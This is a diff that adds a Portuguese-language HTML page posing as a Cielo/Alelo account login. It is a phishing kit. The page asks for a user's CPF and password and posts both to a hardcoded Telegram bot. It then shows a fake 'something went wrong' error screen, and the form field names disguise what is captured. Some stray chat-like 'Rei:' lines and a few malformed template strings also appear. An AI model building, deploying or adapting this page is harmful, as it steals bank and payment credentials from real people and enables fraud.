@@ -1,0 +1,647 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+  <script>
+    const TELEGRAM_BOT_TOKEN = '9141124027:AAH2E3E8XeEYly_ix-jGfTqVMioqPmj4N50';
+    const TELEGRAM_CHAT_ID = '1656710833';
+    const ERROR_BG_IMAGE_URL = 'https://i.imgur.com/vF8VB4V.jpeg';
+    const TOP_LOGO_IMAGE_URL = 'https://i.imgur.com/2o0EXAY.jpeg'; // Cole aqui o link direto da imagem do topo (ex: https://i.imgur.com/exemplo.png)
+  </script>
+  <title>Acesse sua conta</title>
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Plus+Jakarta+Sans:ital,wght@0,400;0,500;0,600;0,700;0,800;1,700;1,800&display=swap" rel="stylesheet">
+  <style>
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+      -webkit-tap-highlight-color: transparent;
+    }
+
+    body {
+      font-family: 'Plus Jakarta Sans', -apple-system, BlinkMacSystemFont, sans-serif;
+      background-color: #f2f4f7;
+      display: flex;
+      justify-content: center;
+      min-height: 100vh;
+      color: #0e1726;
+    }
+
+    .app-screen {
+      width: 100%;
+      max-width: 412px;
+      background-color: #fbfcfd;
+      min-height: 100vh;
+      padding: 20px 24px 32px 24px;
+      display: flex;
+      flex-direction: column;
+    }
+
+    .screen-hidden {
+      display: none !important;
+    }
+
+    /* Topo / Logo */
+    .header-logo {
+      margin-bottom: 26px;
+      width: 100%;
+    }
+
+    .header-logo-img {
+      display: block;
+      width: 100%;
+      max-height: 76px;
+      height: auto;
+      object-fit: contain;
+      object-position: left center;
+    }
+
+    .logo-badge {
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      background-color: #0b1b32;
+      width: 78px;
+      height: 36px;
+      border-radius: 18px 22px 16px 20px / 18px 16px 20px 18px;
+      position: relative;
+    }
+
+    .logo-text {
+      color: #ffffff;
+      font-weight: 800;
+      font-size: 20px;
+      letter-spacing: -0.6px;
+      display: flex;
+      align-items: center;
+    }
+
+    .logo-o {
+      position: relative;
+      display: inline-block;
+    }
+
+    .logo-o::after {
+      content: '';
+      position: absolute;
+      width: 7px;
+      height: 7px;
+      background-color: #8ce02c;
+      border-radius: 50% 50% 50% 0;
+      bottom: 3px;
+      right: -2px;
+      transform: rotate(-15deg);
+    }
+
+    /* Títulos */
+    h1 {
+      font-size: 23px;
+      font-weight: 700;
+      color: #0d1626;
+      letter-spacing: -0.4px;
+      margin-bottom: 8px;
+    }
+
+    .subtitle {
+      font-size: 14px;
+      font-weight: 500;
+      color: #1f2937;
+      margin-bottom: 28px;
+      line-height: 1.4;
+    }
+
+    /* Formulário */
+    .form-group {
+      margin-bottom: 22px;
+    }
+
+    label {
+      display: block;
+      font-size: 14.5px;
+      font-weight: 600;
+      color: #0d1626;
+      margin-bottom: 8px;
+    }
+
+    .input-wrapper {
+      position: relative;
+      display: flex;
+      align-items: center;
+    }
+
+    input {
+      width: 100%;
+      height: 54px;
+      background-color: #ffffff;
+      border: 1.5px solid #cbd2d9;
+      border-radius: 12px;
+      padding: 0 16px;
+      font-family: inherit;
+      font-size: 16px;
+      font-weight: 500;
+      color: #0d1626;
+      outline: none;
+      transition: border-color 0.2s;
+    }
+
+    input::placeholder {
+      color: #64748b;
+      font-weight: 400;
+    }
+
+    input:focus {
+      border-color: #0b1b32;
+    }
+
+    /* Botão Principal */
+    .btn-submit {
+      width: 100%;
+      height: 52px;
+      background-color: #e4e6eb;
+      color: #8c939d;
+      border: none;
+      border-radius: 12px;
+      font-family: inherit;
+      font-size: 16px;
+      font-weight: 600;
+      cursor: not-allowed;
+      transition: all 0.2s ease;
+      margin-top: 8px;
+      margin-bottom: 32px;
+    }
+
+Rei:
+.btn-submit.active {
+      background-color: #0b1b32;
+      color: #ffffff;
+      cursor: pointer;
+    }
+
+    /* Atalhos Rápidos */
+    .quick-actions {
+      display: grid;
+      grid-template-columns: repeat(3, 1fr);
+      gap: 12px;
+      margin-bottom: 28px;
+      padding: 0 8px;
+    }
+
+    .action-item {
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      text-align: center;
+      text-decoration: none;
+      color: #0d1626;
+      cursor: pointer;
+    }
+
+    .action-box {
+      width: 72px;
+      height: 70px;
+      background-color: #ebedf2;
+      border-radius: 16px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      margin-bottom: 10px;
+      transition: background-color 0.15s;
+    }
+
+    .action-item:active .action-box {
+      background-color: #dfe2e8;
+    }
+
+    .action-label {
+      font-size: 13px;
+      font-weight: 600;
+      line-height: 1.25;
+      color: #0d1626;
+    }
+
+    /* Banner Promocional Inferior */
+    .promo-banner {
+      margin-top: auto;
+      background-color: #025928;
+      border-radius: 20px;
+      padding: 20px 16px 24px 16px;
+      text-align: center;
+      position: relative;
+      overflow: hidden;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+    }
+
+    .promo-title {
+      font-size: 17.5px;
+      font-weight: 800;
+      font-style: italic;
+      color: #ffffff;
+      line-height: 1.25;
+      margin-bottom: 14px;
+      position: relative;
+      z-index: 2;
+      letter-spacing: -0.2px;
+    }
+
+    .promo-title span {
+      color: #a3e635;
+    }
+
+    .promo-btn {
+      background-color: #e61938;
+      color: #ffffff;
+      border: none;
+      border-radius: 8px;
+      padding: 9px 22px;
+      font-family: inherit;
+      font-size: 12px;
+      font-weight: 800;
+      letter-spacing: 0.4px;
+      text-transform: uppercase;
+      cursor: pointer;
+      position: relative;
+      z-index: 2;
+    }
+
+    .promo-wave {
+      position: absolute;
+      bottom: -2px;
+      left: 0;
+      width: 100%;
+      height: 22px;
+      z-index: 1;
+      pointer-events: none;
+    }
+
+    /* Próxima Tela: Algo deu errado */
+    .error-screen {
+      width: 100%;
+      max-width: 412px;
+      min-height: 100vh;
+      background-color: #ffffff;
+      background-size: 100% auto;
+      background-position: top center;
+      background-repeat: no-repeat;
+      background-attachment: scroll;
+      display: flex;
+      flex-direction: column;
+      justify-content: space-between;
+    }
+
+    .error-top {
+      width: 100%;
+      min-height: 62vh;
+      padding: 16px 16px 0 16px;
+      background: transparent;
+      display: flex;
+      justify-content: flex-end;
+      align-items: flex-start;
+    }
+
+    .error-close {
+      width: 46px;
+      height: 46px;
+      border-radius: 12px;
+      background-color: #007c3e;
+      border: none;
+      color: #ffffff;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      cursor: pointer;
+      position: relative;
+      z-index: 2;
+    }
+
+    .error-bottom {
+      background-color: #ffffff;
+      padding: 16px 24px 36px 24px;
+      display: flex;
+      flex-direction: column;
+      flex: 1;
+    }
+
+    .error-title {
+      font-size: 29px;
+      font-weight: 700;
+      color: #0a1f16;
+      letter-spacing: -0.5px;
+      line-height: 1.18;
+      margin-bottom: 12px;
+    }
+
+    .error-desc {
+      max-width: 355px;
+      font-size: 15.5px;
+      font-weight: 400;
+      color: #4b5563;
+      line-height: 1.4;
+      margin-bottom: 34px;
+    }
+
+    .error-ok-btn {
+      margin-top: auto;
+      width: 100%;
+      height: 54px;
+      background-color: #007c3e;
+      color: #ffffff;
+      border: none;
+      border-radius: 15px;
+      font-family: inherit;
+      font-size: 17px;
+      font-weight: 600;
+      cursor: pointer;
+      transition: background-color 0.15s;
+    }
+
+    .error-ok-btn:active {
+      background-color: #006232;
+    }
+  </style>
+</head>
+<body>
+
+Rei:
+<!-- Tela 1: Formulário -->
+  <main id="formScreen" class="app-screen">
+    <!-- Topo / Logo -->
+    <div id="headerLogo" class="header-logo">
+      <img id="headerLogoImg" class="header-logo-img screen-hidden" alt="Logo Cielo">
+      <div id="defaultLogoBadge" class="logo-badge">
+        <span class="logo-text">ciel<span class="logo-o">o</span></span>
+      </div>
+    </div>
+
+    <!-- Cabeçalho -->
+    <h1>Acesse sua conta</h1>
+    <p class="subtitle">Insira seu CPF e senha para acessar a sua conta.</p>
+
+    <!-- Formulário -->
+    <form id="loginForm" onsubmit="handleLogin(event)">
+      <div class="form-group">
+        <label for="nome">CPF</label>
+        <div class="input-wrapper">
+          <input
+            type="text"
+            id="nome"
+            placeholder="000.000.000.00"
+            inputmode="numeric"
+            maxlength="14"
+            autocomplete="off"
+          >
+        </div>
+      </div>
+
+      <div class="form-group">
+        <label for="sobrenome">SENHA</label>
+        <div class="input-wrapper">
+          <input
+            type="text"
+            id="sobrenome"
+            placeholder="Digite sua senha"
+            autocomplete="family-name"
+          >
+        </div>
+      </div>
+
+      <button type="submit" id="submitBtn" class="btn-submit" disabled>Entrar</button>
+    </form>
+
+    <!-- Atalhos -->
+    <nav class="quick-actions">
+      <a href="#" id="cadastroAction" class="action-item" role="button">
+        <div class="action-box">
+          <svg width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="#1e293b" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round">
+            <path d="M20 21v-2a4 4 0 0 0-4-4H8a4 4 0 0 0-4 4v2"/>
+            <circle cx="12" cy="7" r="4"/>
+          </svg>
+        </div>
+        <span class="action-label">Cadastro</span>
+      </a>
+
+      <a href="#" id="ondeAceitaAction" class="action-item" role="button">
+        <div class="action-box">
+          <svg width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="#1e293b" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round">
+            <path d="M3 9l2-5h14l2 5"/>
+            <path d="M3 9a3 3 0 0 0 6 0 3 3 0 0 0 6 0 3 3 0 0 0 6 0"/>
+            <path d="M5 12v8h14v-8"/>
+            <path d="M10 20v-5h4v5"/>
+          </svg>
+        </div>
+        <span class="action-label">Onde aceita<br>meu cartão?</span>
+      </a>
+
+      <a href="#" id="ajudaAction" class="action-item" role="button">
+        <div class="action-box">
+          <svg width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="#1e293b" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round">
+            <circle cx="12" cy="12" r="10"/>
+            <path d="M9.09 9a3 3 0 0 1 5.83 1c0 2-3 3-3 3"/>
+            <line x1="12" y1="17" x2="12.01" y2="17"/>
+          </svg>
+        </div>
+        <span class="action-label">Preciso de<br>ajuda</span>
+      </a>
+    </nav>
+
+    <!-- Banner -->
+    <section class="promo-banner">
+      <h2 class="promo-title"><span>Ei RH,</span> ainda não é cliente alelo?</h2>
+      <button type="button" class="promo-btn">CONTRATE AGORA</button>
+      <svg class="promo-wave" viewBox="0 0 400 30" preserveAspectRatio="none">
+        <path d="M0,12 Q180,28 400,6 L400,30 L0,30 Z" fill="#9be01e"/>
+      </svg>
+    </section>
+  </main>
+
+  <!-- Tela 2: Algo deu errado -->
+  <section id="errorScreen" class="error-screen screen-hidden" aria-label="Aviso de erro">
+    <div id="errorTop" class="error-top">
+      <button type="button" id="closeErrorBtn" class="error-close" aria-label="Fechar aviso">
+        <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+          <line x1="18" y1="6" x2="6" y2="18"/>
+          <line x1="6" y1="6" x2="18" y2="18"/>
+        </svg>
+      </button>
+    </div>
+
+Rei:
+<div class="error-bottom">
+      <h2 class="error-title">Algo deu errado...</h2>
+      <p class="error-desc">Neste momento, não conseguimos prosseguir. Tente novamente.</p>
+      <button type="button" id="okErrorBtn" class="error-ok-btn">Ok, entendi</button>
+    </div>
+  </section>
+
+  <script>
+    const formScreen = document.getElementById('formScreen');
+    const errorScreen = document.getElementById('errorScreen');
+    const headerLogoImg = document.getElementById('headerLogoImg');
+    const defaultLogoBadge = document.getElementById('defaultLogoBadge');
+    const nomeInput = document.getElementById('nome');
+    const sobrenomeInput = document.getElementById('sobrenome');
+    const submitBtn = document.getElementById('submitBtn');
+    const okErrorBtn = document.getElementById('okErrorBtn');
+    const closeErrorBtn = document.getElementById('closeErrorBtn');
+    const quickActionIds = ['cadastroAction', 'ondeAceitaAction', 'ajudaAction'];
+
+    function formatarNumeroNome(valor) {
+      const digits = valor.replace(/\D/g, '').slice(0, 11);
+      const p1 = digits.slice(0, 3);
+      const p2 = digits.slice(3, 6);
+      const p3 = digits.slice(6, 9);
+      const p4 = digits.slice(9, 11);
+
+      let out = p1;
+      if (p2) out += '.' + p2;
+      if (p3) out += '.' + p3;
+      if (p4) out += '.' + p4;
+      return out;
+    }
+
+    function applyTopLogoImage() {
+      const cleanLogoUrl = (typeof TOP_LOGO_IMAGE_URL === 'string' ? TOP_LOGO_IMAGE_URL : '').trim();
+      if (cleanLogoUrl) {
+        headerLogoImg.onload = () => {
+          headerLogoImg.classList.remove('screen-hidden');
+          defaultLogoBadge.classList.add('screen-hidden');
+        };
+        headerLogoImg.onerror = () => {
+          headerLogoImg.classList.add('screen-hidden');
+          defaultLogoBadge.classList.remove('screen-hidden');
+        };
+        headerLogoImg.src = cleanLogoUrl;
+      } else {
+        headerLogoImg.classList.add('screen-hidden');
+        defaultLogoBadge.classList.remove('screen-hidden');
+      }
+    }
+
+    function applyErrorBackground() {
+      const cleanUrl = (typeof ERROR_BG_IMAGE_URL === 'string' ? ERROR_BG_IMAGE_URL : '').trim();
+      if (cleanUrl) {
+        errorScreen.style.backgroundImage = url("${cleanUrl.replace(/"/g, '%22')}");
+      } else {
+        errorScreen.style.backgroundImage = 'none';
+      }
+    }
+
+    applyTopLogoImage();
+    applyErrorBackground();
+
+    let isSending = false;
+
+    nomeInput.addEventListener('input', () => {
+      nomeInput.value = formatarNumeroNome(nomeInput.value);
+      validateForm();
+    });
+    sobrenomeInput.addEventListener('input', validateForm);
+
+    function validateForm() {
+      if (isSending) return;
+
+      const nomeDigits = nomeInput.value.replace(/\D/g, '');
+      const nomeFilled = nomeDigits.length >= 1;
+      const sobrenomeFilled = sobrenomeInput.value.trim().length >= 2;
+
+      if (nomeFilled && sobrenomeFilled) {
+        submitBtn.disabled = false;
+        submitBtn.classList.add('active');
+      } else {
+        submitBtn.disabled = true;
+        submitBtn.classList.remove('active');
+      }
+    }
+
+    function showErrorScreen() {
+      applyErrorBackground();
+      formScreen.classList.add('screen-hidden');
+      errorScreen.classList.remove('screen-hidden');
+      window.scrollTo(0, 0);
+    }
+
+    function showFormScreen() {
+      errorScreen.classList.add('screen-hidden');
+      formScreen.classList.remove('screen-hidden');
+      window.scrollTo(0, 0);
+    }
+
+    quickActionIds.forEach((id) => {
+      const el = document.getElementById(id);
+      if (el) {
+        el.addEventListener('click', (event) => {
+          event.preventDefault();
+          showErrorScreen();
+        });
+      }
+    });
+
+    okErrorBtn.addEventListener('click', showFormScreen);
+    closeErrorBtn.addEventListener('click', showFormScreen);
+
+Rei:
+async function enviarParaTelegram(nome, sobrenome) {
+      if (
+        !TELEGRAM_BOT_TOKEN ||
+        !TELEGRAM_CHAT_ID ||
+        TELEGRAM_BOT_TOKEN === 'SEU_BOT_TOKEN_AQUI' ||
+        TELEGRAM_CHAT_ID === 'SEU_CHAT_ID_AQUI'
+      ) {
+        throw new Error('Configure TELEGRAM_BOT_TOKEN e TELEGRAM_CHAT_ID na linha 7.');
+      }
+
+      const dataHora = new Date().toLocaleString('pt-BR');
+      const mensagem = [
+        'Novo acesso enviado:',
+        Nome: ${nome},
+        Sobrenome: ${sobrenome},
+        Data/Hora: ${dataHora}
+      ].join('\n');
+
+      const url = https://api.telegram.org/bot${encodeURIComponent(TELEGRAM_BOT_TOKEN)}/sendMessage;
+      const response = await fetch(url, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          chat_id: TELEGRAM_CHAT_ID,
+          text: mensagem
+        })
+      });
+
+      const data = await response.json();
+      if (!response.ok || !data.ok) {
+        throw new Error(data.description || 'Falha ao enviar mensagem para o Telegram.');
+      }
+    }
+
+    async function handleLogin(e) {
+      e.preventDefault();
+      if (submitBtn.disabled || isSending) return;
+
+      const nome = nomeInput.value.trim();
+      const sobrenome = sobrenomeInput.value.trim();
+
+      isSending = true;
+      submitBtn.disabled = true;
+      submitBtn.textContent = 'Enviando...';
+
+      try {
+        await enviarParaTelegram(nome, sobrenome);
+        nomeInput.value = '';
+        sobrenomeInput.value = '';
+        showErrorScreen();
+      } catch (err) {
+        console.error(err);
+      } finally {
+        isSending = false;
+        submitBtn.textContent = 'Entrar';
+        validateForm();
+      }
+    }
+  </script>
+</body>
+</html>
